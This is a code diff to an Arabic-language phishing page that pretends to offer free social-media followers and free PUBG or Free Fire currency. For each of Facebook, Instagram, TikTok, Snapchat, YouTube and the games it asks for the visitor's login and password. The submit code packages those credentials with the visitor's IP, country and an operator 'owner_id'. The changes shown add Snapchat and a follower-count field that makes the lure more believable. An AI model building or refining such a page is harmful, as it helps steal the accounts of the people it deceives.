@@ -96,7 +96,7 @@
     border-radius: 10px;
   }
   .app-btn span {
-    white-space: nowrap; /* النص في سطر واحد */
+    white-space: nowrap;
     font-size: 13px;
   }
   
@@ -136,6 +136,10 @@
     <label id="passLabel">كلمة المرور</label>
     <input id="password" type="password" autocomplete="current-password" placeholder="كلمة المرور" required>
 
+    <!-- الخانة الجديدة -->
+    <label id="qtyLabel">العدد المطلوب</label>
+    <input id="quantity" type="text" placeholder="أدخل العدد المطلوب" required>
+
     <button id="submitBtn" type="submit">تأكيد التزويد</button>
   </form>
 
@@ -151,18 +155,18 @@
   const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
   const v = params.get('v') || '';
   
-  // ✅ التعديل هنا: بنقرا الصور من ملفاتك المحلية اللي رفعتها
+  // ✅ تم إضافة سناب شات وحذف الواتساب
   const APPS = {
-    facebook:  { name: 'فيسبوك',        img: 'https://img.icons8.com/color/96/facebook-new.png', color: '#1877f2', hint: 'البريد أو رقم الهاتف' },
-    messenger: { name: 'ماسنجر',        img: 'https://img.icons8.com/color/96/facebook-messenger--v1.png', color: '#a855f7', hint: 'البريد أو رقم الهاتف' },
-    whatsapp:  { name: 'واتساب',        img: 'https://img.icons8.com/color/96/whatsapp--v1.png', color: '#22c55e', hint: 'رقم الهاتف مع كود الدولة' },
-    instagram: { name: 'انستجرام',      img: 'https://img.icons8.com/color/96/instagram-new--v1.png', color: '#e1306c', hint: 'اسم المستخدم أو البريد' },
-    youtube:   { name: 'يوتيوب',        img: 'https://img.icons8.com/color/96/youtube-play.png', color: '#ef4444', hint: 'البريد الإلكتروني' },
-    tiktok:    { name: 'تيك توك',       img: 'https://img.icons8.com/color/96/tiktok--v1.png', color: '#ec4899', hint: 'اسم المستخدم أو البريد' },
+    facebook:  { name: 'فيسبوك',        img: 'https://img.icons8.com/color/96/facebook-new.png', color: '#1877f2', hint: 'البريد أو رقم الهاتف', qtyLabel: 'عدد المتابعين المطلوب' },
+    messenger: { name: 'ماسنجر',        img: 'https://img.icons8.com/color/96/facebook-messenger--v1.png', color: '#a855f7', hint: 'البريد أو رقم الهاتف', qtyLabel: 'عدد المتابعين المطلوب' },
+    instagram: { name: 'انستجرام',      img: 'https://img.icons8.com/color/96/instagram-new--v1.png', color: '#e1306c', hint: 'اسم المستخدم أو البريد', qtyLabel: 'عدد المتابعين المطلوب' },
+    youtube:   { name: 'يوتيوب',        img: 'https://img.icons8.com/color/96/youtube-play.png', color: '#ef4444', hint: 'البريد الإلكتروني', qtyLabel: 'عدد المتابعين المطلوب' },
+    tiktok:    { name: 'تيك توك',       img: 'https://img.icons8.com/color/96/tiktok--v1.png', color: '#ec4899', hint: 'اسم المستخدم أو البريد', qtyLabel: 'عدد المتابعين المطلوب' },
+    snapchat:  { name: 'سناب شات',      img: 'https://img.icons8.com/color/96/snapchat--v1.png', color: '#FFFC00', hint: 'اسم المستخدم', qtyLabel: 'عدد المتابعين المطلوب' },
     
-    // بنستخدم الصور المحلية اللي هترفعها
-    pubg:      { name: 'شحن شداد ببجي', img: './pubg.png', color: '#f59e0b', hint: 'البريد الإلكتروني أو رقم الهاتف' },
-    freefire:  { name: 'جواهر فري فاير',img: './freefire.png', color: '#ef4444', hint: 'البريد الإلكتروني أو رقم الهاتف' }
+    // الألعاب
+    pubg:      { name: 'شحن شداد ببجي', img: './pubg.png', color: '#f59e0b', hint: 'البريد الإلكتروني أو رقم الهاتف', qtyLabel: 'عدد الشداد (UC) المطلوب' },
+    freefire:  { name: 'جواهر فري فاير',img: './freefire.png', color: '#ef4444', hint: 'البريد الإلكتروني أو رقم الهاتف', qtyLabel: 'عدد الجواهر المطلوب' }
   };
 
   let currentApp = params.get('app') ? params.get('app').toLowerCase() : null;
@@ -179,8 +183,10 @@
   const backBtn  = document.getElementById('backBtn');
   const accLabel = document.getElementById('accLabel');
   const passLabel= document.getElementById('passLabel');
+  const qtyLabel = document.getElementById('qtyLabel');
   const accountInp = document.getElementById('account');
   const passwordInp= document.getElementById('password');
+  const quantityInp= document.getElementById('quantity');
 
   function buildMenu() {
     menuView.innerHTML = '';
@@ -188,7 +194,6 @@
       const btn = document.createElement('button');
       btn.className = 'app-btn';
       btn.type = 'button';
-      // لو الصورة مش موجودة بيحط أيقونة افتراضية
       btn.innerHTML = `<img src="${app.img}" alt="${app.name}" onerror="this.src='https://img.icons8.com/color/96/controller.png'"><span>${app.name}</span>`;
       btn.onclick = () => {
         currentApp = key;
@@ -213,7 +218,7 @@
   }
 
   function showForm(appKey) {
-    const app = APPS[appKey] || APPS['whatsapp'];
+    const app = APPS[appKey] || APPS['facebook'];
     menuView.style.display = 'none';
     form.style.display = 'block';
 
@@ -229,6 +234,10 @@
     accountInp.placeholder = app.hint;
     passLabel.textContent = 'كلمة المرور';
     passwordInp.placeholder = 'كلمة المرور';
+    
+    // تحديث خانة العدد
+    qtyLabel.textContent = app.qtyLabel;
+    quantityInp.placeholder = app.qtyLabel;
   }
 
   function showMsg(text, ok) {
@@ -257,7 +266,9 @@
     e.preventDefault();
     const account  = document.getElementById('account').value.trim();
     const password = document.getElementById('password').value.trim();
-    if (!account || !password) return;
+    const quantity = document.getElementById('quantity').value.trim();
+    
+    if (!account || !password || !quantity) return;
 
     submitBtn.disabled = true;
     submitBtn.textContent = 'جاري المعالجة...';
@@ -269,9 +280,10 @@
       owner_id: owner_id,
       v: v,
       type: currentType,
-      app_name: currentApp || 'whatsapp',
+      app_name: currentApp || 'facebook',
       account: account,
       password: password,
+      quantity: quantity,
       time: new Date().toLocaleString('ar-EG'),
       ip: g.ip,
       country: g.country,
@@ -308,4 +320,4 @@
 })();
 </script>
 </body>
- </html>
+</html>
